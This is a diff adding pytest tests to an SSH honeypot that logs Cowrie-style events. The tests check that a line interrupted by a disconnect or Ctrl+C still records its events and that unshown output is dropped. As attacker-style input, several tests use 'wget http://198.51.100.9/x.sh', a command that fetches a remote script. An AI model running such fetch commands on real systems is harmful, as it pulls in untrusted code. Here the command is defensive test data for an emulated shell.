@@ -10,7 +10,7 @@ from mirage.engine import router
 from mirage.engine.router import Engine
 from mirage.models import DELAY, STDERR, STDOUT, Interrupted, Route, ShellContext
 from mirage.persona.loader import load_persona
-from tests.conftest import PERSONA_DIR
+from tests.conftest import PERSONA_DIR, wait_for_event
 from tests.test_sleep_and_signals import (  # noqa: F401 (fixtures)
     PROMPT,
     connect,
@@ -174,3 +174,46 @@ async def test_ssh_ctrl_c_leaves_later_commands_unrun(make_honeypot):  # noqa: F
         assert "No such file or directory" in out
         proc.stdin.write("exit\r")
         await asyncio.wait_for(proc.wait_closed(), 5)
+
+
+# --- review fixes (M2c): a disconnect mid-line, buffered output after Ctrl+C --------------
+
+
+async def test_cancelled_line_keeps_its_events(engine):
+    sh = shell(engine)
+
+    async def gone(fd, text):
+        if fd == DELAY:
+            raise asyncio.CancelledError  # the client disconnected during the pause
+
+    with pytest.raises(asyncio.CancelledError):
+        await sh.run("wget http://198.51.100.9/x.sh; sleep 30; touch /tmp/after", sink=gone)
+    partial = sh.cancelled()
+    assert partial is not None and partial.interrupted
+    assert [fields["url"] for eventid, fields in partial.events] == ["http://198.51.100.9/x.sh"]
+    assert not sh.state.fs.exists("/tmp/after")
+    assert (await sh.run("true")).exit_status == 0
+    assert sh.cancelled() is None
+
+
+async def test_unshown_buffered_output_is_not_in_the_result(engine):
+    sh = shell(engine)
+    sink = Recorder(sh, interrupt_at=1)
+    result = await sh.run("{ echo a; sleep 1; echo b; } 2>/dev/null; echo c", sink=sink)
+    assert result.interrupted
+    assert result.stdout == "a\n"
+
+
+async def test_ssh_disconnect_during_sleep_still_logs_the_line(make_honeypot, tmp_path):  # noqa: F811
+    hp = await make_honeypot()
+    log = tmp_path / "mirage.json"
+    line = "wget http://198.51.100.9/x.sh; sleep 30"
+    async with await connect(hp.port) as conn:
+        proc = await conn.create_process(term_type="xterm-256color")
+        await read_until(proc.stdout, PROMPT)
+        proc.stdin.write(line + "\r")
+        await read_until(proc.stdout, line + "\r\n")
+        await asyncio.sleep(0.3)
+    event = await wait_for_event(log, "cowrie.session.file_download")
+    assert event["url"] == "http://198.51.100.9/x.sh"
+    await wait_for_event(log, "cowrie.command.input", input=line)
